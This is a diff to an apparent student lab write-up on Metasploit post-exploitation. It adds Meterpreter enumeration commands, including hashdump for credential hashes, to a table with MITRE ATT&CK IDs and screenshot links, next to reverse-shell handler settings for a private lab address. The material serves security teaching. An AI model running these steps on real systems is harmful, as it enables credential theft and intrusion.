@@ -41,6 +41,7 @@
    * `set LHOST 10.0.17.49`
    * `set LPORT 8443`
    * `exploit`
+<img width="496" height="417" alt="image" src="https://github.com/user-attachments/assets/49698c5f-bbc5-43e1-bf21-f6c1cdfca707" />
 
 
 # 💯Submission💯 
@@ -54,15 +55,47 @@
 
 | Enumeration LOLBIN | Command Executed| What it reveals to an attacker | MITRE ATT&CK technique ID |
 | - | - | - | - |
-| ipconfig | - | - | T1016 | 
-| sysinfo | - | - | T1082 | 
-| ps | - | - | T1059.001 | 
+| ipconfig | `ipconfig` | - | T1016 | 
+| sysinfo | `sysinfo` | - | T1082 | 
+| ps | `ps` | - | T1059.001 | 
 | netstat | `netstat -an` | - | T1049 | 
-| whoami | - | - | T1033 | 
-| tasklist | - | - | T1057 | 
-| net | - | - | T1087 |
-| arp | - | - | T1557.002 |
-| route | - | - | T1016 |
+| getsid | `getsid` | - | - | 
+| hashdump | `hashdump` | - |  - | 
+| idle time | `idletime` | - | - |
+| arp | `arp` | - | T1557.002 |
+| route | `route` | - | T1016 |
+
+### ⚡Ipconfig⚡
+<img width="340" height="266" alt="image" src="https://github.com/user-attachments/assets/8de8558e-5de7-49ab-b11c-3f62eba3fb2d" />
+
+### ⚡sysinfo⚡
+<img width="325" height="132" alt="image" src="https://github.com/user-attachments/assets/aa23f5da-3b38-42a9-927b-e57ca86ad876" />
+
+
+### ⚡ps⚡
+<img width="679" height="235" alt="image" src="https://github.com/user-attachments/assets/e35ae874-dc70-4d67-a54a-371fbe8a2ccb" />
+
+
+### ⚡netstat⚡
+<img width="565" height="280" alt="image" src="https://github.com/user-attachments/assets/9a24222b-66a8-452d-ad56-bb135ecbe216" />
+
+### ⚡getsid⚡
+<img width="178" height="79" alt="image" src="https://github.com/user-attachments/assets/970dd62c-c36e-43af-8153-c8eeb7948e51" />
+
+
+### ⚡hashdump⚡
+<img width="533" height="113" alt="image" src="https://github.com/user-attachments/assets/9a657b04-1c47-45ed-8445-424e9e88c5d0" />
+
+
+### ⚡idletime⚡
+<img width="341" height="64" alt="image" src="https://github.com/user-attachments/assets/2780576b-4f81-45bb-8143-17496543c563" />
+
+
+### ⚡arp⚡
+<img width="463" height="266" alt="image" src="https://github.com/user-attachments/assets/c4a55e97-6437-48fc-8082-780ea5a68556" />
+
+### ⚡route⚡
+<img width="478" height="360" alt="image" src="https://github.com/user-attachments/assets/67cceda2-bdff-415b-a252-448737d25f74" />
 
 ### ❓Questions❓ 
 1. Why would you use reverse_https instead of reverse_tcp? 
